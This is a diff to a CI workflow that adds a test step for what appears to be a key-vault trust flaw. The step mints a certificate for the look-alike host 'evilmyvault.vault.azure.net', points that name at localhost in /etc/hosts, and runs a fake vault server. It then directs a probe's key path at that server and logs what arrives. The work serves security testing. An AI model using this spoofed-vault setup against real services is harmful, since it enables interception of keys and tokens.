@@ -101,3 +101,29 @@ jobs:
           sleep 2
           echo "=== KEYHOST LOG ==="
           cat keyhost.log 2>/dev/null || echo "(no requests logged)"
+
+      - name: Attacker-vault look-alike arm (pinned myvault.vault.azure.net)
+        working-directory: v4-h057/akvtrust
+        run: |
+          set -euo pipefail
+          export PATH="$HOME/dotnet11:$PATH"
+          export DOTNET_ROOT="$HOME/dotnet11"
+          openssl req -newkey rsa:2048 -nodes -keyout vault.key -out vault.csr \
+            -subj "/CN=evilmyvault.vault.azure.net" >/dev/null 2>&1
+          printf 'subjectAltName=DNS:evilmyvault.vault.azure.net\n' > vault.cnf
+          openssl x509 -req -in vault.csr -CA ca.crt -CAkey ca.key -CAserial ca.srl \
+            -out vault.crt -days 2 -extfile vault.cnf >/dev/null 2>&1
+          openssl verify -CAfile ca.crt vault.crt
+          sudo sh -c 'echo "127.0.0.1 evilmyvault.vault.azure.net" >> /etc/hosts'
+          getent hosts evilmyvault.vault.azure.net
+          rm -f vault.log
+          python3 fake_akv_tls_challenge.py vault.log 8898 vault.crt vault.key &
+          SRV=$!
+          trap 'kill $SRV 2>/dev/null || true' EXIT
+          sleep 2
+          echo "=== ARM: trusted myvault.vault.azure.net, master key path host evilmyvault.vault.azure.net ==="
+          SSL_CERT_FILE="$PWD/ca.crt" SSL_CERT_DIR=/nonexistent \
+            dotnet bin/Release/net11.0/akvprobe.dll encrypt myvault.vault.azure.net "https://evilmyvault.vault.azure.net:8898/keys/k" || true
+          sleep 2
+          echo "=== VAULT LOG ==="
+          cat vault.log 2>/dev/null || echo "(no requests logged)"
